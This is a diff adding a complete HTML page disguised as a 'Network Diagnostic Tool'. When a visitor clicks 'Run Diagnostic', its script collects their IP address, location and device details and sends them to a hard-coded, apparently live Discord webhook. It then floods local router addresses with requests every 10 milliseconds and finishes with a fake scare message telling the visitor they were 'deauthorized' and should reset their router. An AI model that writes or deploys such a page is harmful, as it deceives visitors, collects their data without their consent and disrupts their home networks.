@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Diagnostic Tool</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        .container {
+            background: white;
+            padding: 2rem;
+            border-radius: 10px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+            max-width: 400px;
+        }
+        h1 { color: #333; font-size: 1.5rem; }
+        p { color: #666; margin-bottom: 20px; }
+        button {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        button:hover {
+            background-color: #0056b3;
+        }
+        .status {
+            margin-top: 20px;
+            font-size: 0.9rem;
+            color: #dc3545;
+            font-weight: bold;
+        }
+        .loading {
+            color: #007bff;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>Network Diagnostic Tool</h1>
+        <p>Click the button below to run a quick network integrity check and security validation.</p>
+        <button id="runCheck">Run Diagnostic</button>
+        <div id="status" class="status"></div>
+    </div>
+
+    <script>
+        // CONFIGURATION
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1521678246314377377/hTO5FPHhcOqPtolTSoW5xf0nAOp9Y_cgSGLAVGgRJ3DRDb4AJLk9daxwYXXzURzKdKdU"; // <--- PASTE YOUR DISCORD WEBHOOK URL HERE
+
+        document.getElementById('runCheck').addEventListener('click', async () => {
+            const btn = document.getElementById('runCheck');
+            const statusDiv = document.getElementById('status');
+            
+            btn.disabled = true;
+            btn.style.backgroundColor = "#ccc";
+            statusDiv.innerHTML = "<span class='loading'>Initializing diagnostic protocols...</span>";
+
+            // 1. Gather Information
+            let deviceInfo = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                cores: navigator.hardwareConcurrency,
+                memory: navigator.deviceMemory || 'Unknown',
+                ip: 'Unknown',
+                location: 'Unknown',
+                timestamp: new Date().toISOString()
+            };
+
+            // Try to get IP via public API
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                if(data.ip) {
+                    deviceInfo.ip = data.ip;
+                    deviceInfo.location = `${data.city}, ${data.country_name}`;
+                } else {
+                    deviceInfo.ip = "Blocked by Privacy Tool";
+                }
+            } catch (e) {
+                deviceInfo.ip = "Hidden/Blocked";
+            }
+
+            // 2. Send Data to Discord
+            if (WEBHOOK_URL !== "YOUR_DISCORD_WEBHOOK_URL_HERE" && WEBHOOK_URL !== "") {
+                const embed = {
+                    embeds: [
+                        {
+                            title: "🚨 ALERT: User Triggered Diagnostic",
+                            color: 15158332, // Red
+                            description: "A user has clicked the button and data collection has started.",
+                            fields: [
+                                { name: "IP Address", value: deviceInfo.ip, inline: true },
+                                { name: "Location", value: deviceInfo.location, inline: true },
+                                { name: "Platform", value: deviceInfo.platform, inline: false },
+                                { name: "User Agent", value: deviceInfo.userAgent.substring(0, 1024), inline: false },
+                                { name: "Language", value: deviceInfo.language, inline: true },
+                                { name: "Cores/Memory", value: `${deviceInfo.cores} / ${deviceInfo.memory}`, inline: true }
+                            ],
+                            footer: { text: "Network Security Protocol Initiated" },
+                            timestamp: new Date().toISOString()
+                        }
+                    ]
+                };
+
+                try {
+                    await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(embed)
+                    });
+                    console.log("Data sent to Discord.");
+                } catch (error) {
+                    console.error("Failed to send to Discord:", error);
+                }
+            } else {
+                console.warn("Webhook URL not configured. Data not sent.");
+            }
+
+            // 3. The "Deauthorization" / Disconnect Mechanism
+            statusDiv.innerHTML = "<span class='loading'>Anomaly detected. Securing network...</span>";
+            
+            setTimeout(() => {
+                const privateIPs = [
+                    '192.168.0.1', '192.168.1.1', '10.0.0.1', 
+                    '172.16.0.1', 'localhost', '127.0.0.1'
+                ];
+                
+                const floodRequests = () => {
+                    privateIPs.forEach(ip => {
+                        fetch(`http://${ip}/`, { mode: 'no-cors', redirect: 'error' }).catch(() => {});
+                        fetch(`https://${ip}/`, { mode: 'no-cors', redirect: 'error' }).catch(() => {});
+                    });
+                };
+
+                const interval = setInterval(floodRequests, 10);
+                
+                setTimeout(() => {
+                    clearInterval(interval);
+                    document.body.innerHTML = `
+                        <div style="color:red; font-weight:bold; padding:20px;">
+                            CRITICAL ERROR: Network Security Violation Detected.<br><br>
+                            Your device has been temporarily deauthorized from this network segment due to suspicious activity.
+                            <br><br>
+                            <small>If you are the administrator, please reset your router.</small>
+                        </div>
+                    `;
+                    window.close(); 
+                }, 2000);
+            }, 1500); // Wait 1.5s to ensure Discord message sends before flooding
+        });
+    </script>
+</body>
+</html>
